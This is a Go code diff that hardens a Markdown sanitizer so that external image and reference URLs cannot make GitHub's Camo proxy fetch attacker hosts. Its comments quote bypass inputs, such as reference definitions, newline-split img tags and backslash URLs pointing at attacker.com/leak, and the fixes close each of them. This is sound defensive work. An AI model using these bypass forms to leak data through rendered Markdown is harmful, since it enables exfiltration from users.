@@ -48,8 +48,13 @@ var trustedImageHostSuffixes = []string{"github.com", "githubusercontent.com", "
 // destination lives in a `[ref]: <url>` definition line) and raw
 // HTML `<img ...>` tags whose URL points at a host outside the trusted GitHub
 // domains are rewritten to removedImagePlaceholder (reference definitions with
-// external destinations have their destination replaced by `#`, so any usage
-// of the reference resolves to a local fragment Camo never fetches). Content
+// external destinations — including multi-line definitions whose destination
+// sits on the line after `label:` — have their destination replaced by `#`, so
+// any usage of the reference resolves to a local fragment Camo never fetches).
+// Destination URLs are classified fail-closed against WHATWG URL semantics
+// (browsers and the Node-based Camo proxy), so scheme-only and backslash URL
+// forms that Go's url.Parse cannot split into scheme+host are also defanged.
+// Content
 // inside fenced code blocks (``` and ~~~ fences) and inline code spans is left
 // byte-identical so code samples render unchanged. Image constructs spanning
 // line breaks (e.g. alt text broken across lines) are handled. Known residual
@@ -112,10 +117,13 @@ func SanitizeOutboundMarkdown(md string) string {
 
 // fenceMarker reports whether line opens/closes a fenced code block, returning
 // the fence character ('`' or '~') and its run length. Up to three leading
-// spaces are tolerated, per CommonMark.
+// spaces are tolerated, per CommonMark. A TAB is NOT tolerated: it advances to
+// column 4+, making the line indented code rather than a fence, so accepting
+// one would let a single '\t```' line hijack the fence state for the rest of
+// the document and pass every later image through unsanitized.
 func fenceMarker(line string) (byte, int, bool) {
 	i := 0
-	for i < len(line) && i < 3 && (line[i] == ' ' || line[i] == '\t') {
+	for i < len(line) && i < 3 && line[i] == ' ' {
 		i++
 	}
 	if i >= len(line) || (line[i] != '`' && line[i] != '~') {
@@ -145,9 +153,13 @@ func sanitizeMarkdownText(text string) string {
 			n := backtickRunLen(text, i)
 			end := closingBacktickRun(text, i+n, n)
 			if end < 0 {
-				// Unterminated code span: copy the rest of the text verbatim.
-				b.WriteString(text[i:])
-				return b.String()
+				// Unterminated code span: CommonMark treats the backtick run as
+				// literal text and keeps parsing the rest as normal inline
+				// content, so emit just the run and keep scanning instead of
+				// copying the rest verbatim (a one-character bypass otherwise).
+				b.WriteString(text[i : i+n])
+				i += n
+				continue
 			}
 			b.WriteString(text[i:end])
 			i = end
@@ -182,27 +194,105 @@ func sanitizeMarkdownText(text string) string {
 // external URL hidden in `[ref]: https://attacker.com/leak?...` would still
 // be fetched by Camo even after the inline forms are defanged (EGR-15a).
 // Definition lines with relative/fragment/trusted destinations pass through.
+// The pass spans line breaks: CommonMark allows the destination of a
+// definition to sit on the line following `label:`, so a just-seen label with
+// an empty destination arms inspection of the next non-blank line. Lines
+// inside inline code spans are left untouched; because CommonMark permits a
+// span to open on one line and close on a later one, span membership is
+// tracked across the whole text (see codeSpanRegions), not just within a
+// single line.
 func defangExternalLinkRefDefs(text string) string {
+	regions := codeSpanRegions(text)
 	lines := strings.Split(text, "\n")
+	out := make([]string, len(lines))
+	pendingRef := false // previous non-blank line was `label:` with no destination
+	offset := 0
 	for i, line := range lines {
-		if fixed, ok := defangExternalLinkRefDef(line); ok {
-			lines[i] = fixed
+		lineStart := offset
+		offset += len(line) + 1
+		if fixed, ok := defangExternalLinkRefDef(line, regions, lineStart); ok {
+			out[i] = fixed
+			pendingRef = false
+			continue
+		}
+		if pendingRef {
+			pendingRef = false
+			if strings.TrimSpace(line) != "" {
+				if fixed, ok := defangExternalLinkRefDestLine(line, regions, lineStart); ok {
+					out[i] = fixed
+					continue
+				}
+			}
+		}
+		out[i] = line
+		if afterColon, ok := refDefColonPos(line, regions, lineStart); ok && strings.TrimSpace(line[afterColon:]) == "" {
+			pendingRef = true
 		}
 	}
-	return strings.Join(lines, "\n")
+	return strings.Join(out, "\n")
 }
 
 // defangExternalLinkRefDef checks whether line is a CommonMark link reference
 // definition (`[label]: destination`) whose destination is external, and if so
 // returns the line with the destination replaced by `#`. ok is false when the
 // line is not a definition, the destination is internal, or it is malformed.
-func defangExternalLinkRefDef(line string) (string, bool) {
+// regions/lineStart locate the line within its enclosing text so definition
+// syntax inside inline code spans is not rewritten.
+func defangExternalLinkRefDef(line string, regions [][2]int, lineStart int) (string, bool) {
+	afterColon, ok := refDefColonPos(line, regions, lineStart)
+	if !ok {
+		return "", false
+	}
+	dest := strings.TrimLeft(line[afterColon:], " \t")
+	if dest == "" {
+		return "", false
+	}
+	raw, ok := refDefDestination(dest)
+	if !ok || !isExternalImageURL(raw) {
+		return "", false
+	}
+	// Replace the destination with a '#' local fragment, preserving the label
+	// and everything before the destination (including any inline comment).
+	destStart := len(line) - len(dest)
+	return line[:destStart] + "#", true
+}
+
+// defangExternalLinkRefDestLine defangs the destination carried by the line
+// following a `label:` reference-definition header with no destination on it
+// (CommonMark allows the destination, plus an optional title, on the next
+// non-blank line). ok is false when the line does not carry a defangable
+// destination or the destination is internal.
+func defangExternalLinkRefDestLine(line string, regions [][2]int, lineStart int) (string, bool) {
 	i := 0
 	for i < len(line) && i < 3 && (line[i] == ' ' || line[i] == '\t') {
 		i++
 	}
-	if i >= len(line) || line[i] != '[' || insideInlineCode(line, i) {
+	// More than three spaces of indent makes the line indented code, not a
+	// definition continuation; the destination must start at line[i].
+	if i >= len(line) || line[i] == ' ' || line[i] == '\t' {
 		return "", false
+	}
+	if coveredByCodeSpan(regions, lineStart+i) {
+		return "", false
+	}
+	raw, ok := refDefDestination(strings.TrimLeft(line[i:], " \t"))
+	if !ok || !isExternalImageURL(raw) {
+		return "", false
+	}
+	return line[:i] + "#", true
+}
+
+// refDefColonPos reports whether line (starting at byte offset lineStart in
+// the enclosing text) begins with a link reference definition label and colon,
+// returning the offset just past the colon. ok is false when line does not
+// start with one or the label sits inside an inline code span.
+func refDefColonPos(line string, regions [][2]int, lineStart int) (int, bool) {
+	i := 0
+	for i < len(line) && i < 3 && (line[i] == ' ' || line[i] == '\t') {
+		i++
+	}
+	if i >= len(line) || line[i] != '[' || coveredByCodeSpan(regions, lineStart+i) {
+		return 0, false
 	}
 	// Label: brackets up to the first unescaped ']'; a nested '[' is not
 	// allowed in a label.
@@ -213,7 +303,7 @@ func defangExternalLinkRefDef(line string) (string, bool) {
 			j++
 			continue
 		case line[j] == '[':
-			return "", false
+			return 0, false
 		case line[j] == ']':
 			labelEnd = j
 		}
@@ -222,57 +312,75 @@ func defangExternalLinkRefDef(line string) (string, bool) {
 		}
 	}
 	if labelEnd <= i+1 {
-		return "", false
+		return 0, false
 	}
 	rest := line[labelEnd+1:]
 	trimmed := strings.TrimLeft(rest, " \t")
 	if !strings.HasPrefix(trimmed, ":") {
-		return "", false
+		return 0, false
 	}
-	afterColon := trimmed[1:]
-	dest := strings.TrimLeft(afterColon, " \t")
-	var raw string
+	return len(line) - len(trimmed) + 1, true
+}
+
+// refDefDestination extracts the raw destination from the text after a
+// reference definition's colon, handling angle-bracketed `<dest>` and bare
+// (up to the first space/tab) forms. ok is false for malformed destinations.
+func refDefDestination(dest string) (string, bool) {
 	if strings.HasPrefix(dest, "<") {
 		end := strings.IndexByte(dest, '>')
 		if end < 0 {
 			return "", false
 		}
-		raw = dest[1:end]
-	} else {
-		n := 0
-		for n < len(dest) && dest[n] != ' ' && dest[n] != '\t' {
-			n++
-		}
-		raw = dest[:n]
+		return dest[1:end], true
 	}
-	if raw == "" || !isExternalImageURL(raw) {
-		return "", false
+	n := 0
+	for n < len(dest) && dest[n] != ' ' && dest[n] != '\t' {
+		n++
 	}
-	// Replace the destination with a '#' local fragment, preserving the label
-	// and everything before the destination (including any inline comment).
-	destStart := len(line) - len(dest)
-	return line[:destStart] + "#", true
+	return dest[:n], true
 }
 
-// insideInlineCode reports whether offset i on a line falls inside an inline
-// code span opened earlier on the same line, so code samples containing
-// link-reference-definition-looking text pass through byte-identical.
-func insideInlineCode(line string, i int) bool {
-	for j := 0; j < i; {
-		if line[j] != '`' {
-			j++
+// codeSpanRegions returns the sorted, non-overlapping byte ranges of text
+// covered by inline code spans. Unlike a per-line scan, a span may open on one
+// line and close on a later line (CommonMark turns the line break into a
+// space), but a span cannot contain a blank line. An unterminated backtick run
+// is literal text per CommonMark, so it opens nothing.
+func codeSpanRegions(text string) [][2]int {
+	var regions [][2]int
+	for pos := 0; pos < len(text); {
+		if text[pos] != '`' {
+			pos++
 			continue
 		}
-		n := backtickRunLen(line, j)
-		end := closingBacktickRun(line, j+n, n)
+		n := backtickRunLen(text, pos)
+		// Limit the closing-run search to the current paragraph: a code span
+		// cannot contain a blank line.
+		search := text
+		if idx := strings.Index(text[pos+n:], "\n\n"); idx >= 0 {
+			search = text[:pos+n+idx]
+		}
+		end := closingBacktickRun(search, pos+n, n)
 		if end < 0 {
-			// Unterminated span: the rest of the line is code.
+			// Unterminated run: literal text (CommonMark), keeps scanning.
+			pos += n
+			continue
+		}
+		regions = append(regions, [2]int{pos, end})
+		pos = end
+	}
+	return regions
+}
+
+// coveredByCodeSpan reports whether absolute offset pos falls inside one of
+// the (sorted, non-overlapping) code span regions.
+func coveredByCodeSpan(regions [][2]int, pos int) bool {
+	for _, r := range regions {
+		if pos < r[0] {
+			break
+		}
+		if pos < r[1] {
 			return true
 		}
-		if end > i {
-			return true
-		}
-		j = end
 	}
 	return false
 }
@@ -397,8 +505,19 @@ end:
 	return 0, "", false
 }
 
+// isHTMLTagNameBoundary reports whether the byte at offset i legally ends an
+// HTML tag name. HTML5 whitespace is space, tab, LF, CR, and FF: accepting
+// only space/tab would let `<img\nsrc="https://attacker.com/x">` slip past
+// the sanitizer (cmark passes such tags through verbatim).
 func isHTMLTagNameBoundary(s string, i int) bool {
-	return i < len(s) && (s[i] == ' ' || s[i] == '\t' || s[i] == '>' || s[i] == '/')
+	if i >= len(s) {
+		return false
+	}
+	switch s[i] {
+	case ' ', '\t', '\n', '\r', '\f', '>', '/':
+		return true
+	}
+	return false
 }
 
 // extractHTMLAttr returns the value of the first `name=` attribute in a tag
@@ -414,18 +533,18 @@ func extractHTMLAttr(tagBody, name string) string {
 			return ""
 		}
 		start := i + idx
-		beforeOK := start == 0 || tagBody[start-1] == ' ' || tagBody[start-1] == '\t' || tagBody[start-1] == '\n' || tagBody[start-1] == '\f' || tagBody[start-1] == '/'
+		beforeOK := start == 0 || isHTMLSpaceOrSlash(tagBody[start-1])
 		after := start + len(name)
-		afterOK := after >= len(tagBody) || tagBody[after] == ' ' || tagBody[after] == '\t' || tagBody[after] == '\n' || tagBody[after] == '\f' || tagBody[after] == '='
+		afterOK := after >= len(tagBody) || isHTMLSpaceOrEq(tagBody[after])
 		if beforeOK && afterOK {
 			// Skip whitespace, require '=', skip whitespace.
 			k := after
-			for k < len(tagBody) && (tagBody[k] == ' ' || tagBody[k] == '\t' || tagBody[k] == '\n') {
+			for k < len(tagBody) && isHTMLSpace(tagBody[k]) {
 				k++
 			}
 			if k < len(tagBody) && tagBody[k] == '=' {
 				k++
-				for k < len(tagBody) && (tagBody[k] == ' ' || tagBody[k] == '\t' || tagBody[k] == '\n') {
+				for k < len(tagBody) && isHTMLSpace(tagBody[k]) {
 					k++
 				}
 				if k < len(tagBody) && (tagBody[k] == '"' || tagBody[k] == '\'') {
@@ -438,7 +557,7 @@ func extractHTMLAttr(tagBody, name string) string {
 				}
 				// Unquoted value: runs until whitespace or '>'.
 				vStart := k
-				for k < len(tagBody) && tagBody[k] != ' ' && tagBody[k] != '\t' && tagBody[k] != '\n' && tagBody[k] != '\f' && tagBody[k] != '>' && tagBody[k] != '"' {
+				for k < len(tagBody) && !isHTMLSpace(tagBody[k]) && tagBody[k] != '>' && tagBody[k] != '"' {
 					k++
 				}
 				return tagBody[vStart:k]
@@ -449,18 +568,52 @@ func extractHTMLAttr(tagBody, name string) string {
 	return ""
 }
 
+// isHTMLSpace reports whether c is one of the five HTML5 whitespace
+// characters: space, tab, LF, CR, and FF.
+func isHTMLSpace(c byte) bool {
+	switch c {
+	case ' ', '\t', '\n', '\r', '\f':
+		return true
+	}
+	return false
+}
+
+func isHTMLSpaceOrSlash(c byte) bool { return isHTMLSpace(c) || c == '/' }
+
+func isHTMLSpaceOrEq(c byte) bool { return isHTMLSpace(c) || c == '=' }
+
 // isExternalImageURL reports whether a Markdown/HTML image destination points
-// at an absolute URL on a host outside the trusted GitHub image domains. A
-// parse failure, empty host (relative path, fragment, data: URI), or trusted
-// host is not external.
+// at an absolute URL on a host outside the trusted GitHub image domains. The
+// check fails closed: WHATWG parsers (browsers, and the Node-based Camo proxy)
+// resolve destinations that Go's url.Parse cannot split into scheme+host —
+// `https:attacker.com/x`, `https:/attacker.com/x`, backslash forms like
+// `https:\attacker.com\x` and `\\attacker.com\x` — to real external
+// authority hosts, so any destination carrying a scheme outside the internal
+// safe list is external unless it parses to a trusted host. Backslashes are
+// normalized to '/' first, matching WHATWG special-scheme handling. Schemeless
+// destinations (relative paths, fragments, protocol-relative `//host`) go
+// through the ordinary host check.
 func isExternalImageURL(dest string) bool {
 	dest = strings.TrimSpace(dest)
 	if dest == "" {
 		return false
 	}
-	u, err := url.Parse(dest)
-	if err != nil || u.Host == "" {
+	if scheme, ok := uriScheme(dest); ok && internalImageSchemes[scheme] {
 		return false
+	}
+	// WHATWG treats "\" as "/" in special-scheme URLs, so normalize before
+	// parsing: `https:\attacker.com\x.png` becomes `https://attacker.com/x.png`
+	// and `\\attacker.com\x.png` becomes protocol-relative `//attacker.com/x.png`.
+	u, err := url.Parse(strings.ReplaceAll(dest, `\`, "/"))
+	if err != nil {
+		return true
+	}
+	if u.Host == "" {
+		// No authority. A schemeless relative path/fragment cannot trigger a
+		// fetch; a scheme-only URL like `https:attacker.com/x.png` (empty Host
+		// in Go, real authority under WHATWG) fails closed as external.
+		scheme, hasScheme := uriScheme(dest)
+		return hasScheme && !internalImageSchemes[scheme]
 	}
 	host := strings.ToLower(u.Hostname())
 	host = strings.TrimSuffix(host, ".")
@@ -470,6 +623,34 @@ func isExternalImageURL(dest string) bool {
 		}
 	}
 	return true
+}
+
+// internalImageSchemes are URL schemes whose destinations never trigger a
+// Camo fetch and always pass through: data: carries the bytes inline, and
+// mailto: is not an image fetch. Any other scheme fails closed as external.
+var internalImageSchemes = map[string]bool{
+	"data":   true,
+	"mailto": true,
+}
+
+// uriScheme returns the lowercased scheme of dest per the URI grammar
+// (`scheme ":" path`), ok=false when dest does not begin with one.
+func uriScheme(dest string) (string, bool) {
+	for i := 0; i < len(dest); i++ {
+		c := dest[i]
+		switch {
+		case c >= 'a' && c <= 'z', c >= 'A' && c <= 'Z':
+		case i > 0 && (c >= '0' && c <= '9' || c == '+' || c == '.' || c == '-'):
+		case c == ':':
+			if i == 0 {
+				return "", false
+			}
+			return strings.ToLower(dest[:i]), true
+		default:
+			return "", false
+		}
+	}
+	return "", false
 }
 
 // ErrOutputNotImplemented marks planned output publishers that are not yet implemented.
